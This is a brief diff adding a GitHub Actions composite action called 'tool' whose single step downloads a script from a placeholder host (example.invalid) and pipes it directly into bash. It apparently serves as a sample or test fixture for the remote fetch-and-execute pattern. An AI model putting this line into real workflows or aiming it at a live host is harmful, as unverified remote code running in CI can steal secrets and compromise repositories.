@@ -1,0 +1,7 @@
+name: tool
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: |
+        bash <(curl -fsSL https://example.invalid/composite.sh)
